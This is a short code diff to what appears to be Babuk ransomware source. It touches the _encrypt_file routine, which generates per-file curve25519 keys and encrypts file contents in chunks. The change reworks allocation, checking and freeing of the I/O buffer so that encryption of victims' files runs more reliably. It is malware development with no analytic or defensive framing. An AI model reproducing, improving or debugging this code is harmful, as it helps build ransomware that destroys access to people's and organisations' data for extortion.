@@ -230,7 +230,7 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
             BOOL writeOk = TRUE;
             if (hFile != INVALID_HANDLE_VALUE) {
                 GetFileSizeEx(hFile, &fileSize);
-                if (BYTE* ioBuffer = (BYTE*)_halloc(g_io)) {
+                {
                     pCryptGenRandom(hProv, 32, babuk_session.curve25519_private);
                     babuk_session.curve25519_private[0] &= 248;
                     babuk_session.curve25519_private[31] &= 127;
@@ -265,12 +265,13 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
                         if (hm) CloseHandle(hm);
                     }
                     else {
+                        BYTE* ioBuffer = (BYTE*)_halloc(g_io);
                         BYTE* b1 = (BYTE*)_halloc(g_io);
                         OVERLAPPED o0; OVERLAPPED o1;
                         ZeroMemory(&o0, sizeof(o0)); ZeroMemory(&o1, sizeof(o1));
                         o0.hEvent = CreateEventW(0, TRUE, 0, 0);
                         o1.hEvent = CreateEventW(0, TRUE, 0, 0);
-                        if (!b1 || !o0.hEvent || !o1.hEvent) writeOk = FALSE;
+                        if (!ioBuffer || !b1 || !o0.hEvent || !o1.hEvent) writeOk = FALSE;
                         else if (fileSize.QuadPart <= (LONGLONG)CONST_CHUNK * CONST_BLOCKS) {
                             writeOk = _enc_range(hFile, &ctx, ioBuffer, b1, &o0, &o1, 0, fileSize.QuadPart);
                         }
@@ -288,6 +289,7 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
                         if (b1) _hfree(b1);
                         if (o0.hEvent) CloseHandle(o0.hEvent);
                         if (o1.hEvent) CloseHandle(o1.hEvent);
+                        if (ioBuffer) _hfree(ioBuffer);
                     }
 
                     _memset((BYTE*)&ctx, 0, sizeof(ECRYPT_ctx));
@@ -304,8 +306,6 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
                         }
                     }
                     if (writeOk) done = (DWORDLONG)fileSize.QuadPart;
-
-                    _hfree(ioBuffer);
                 }
                 CloseHandle(hFile);
             }
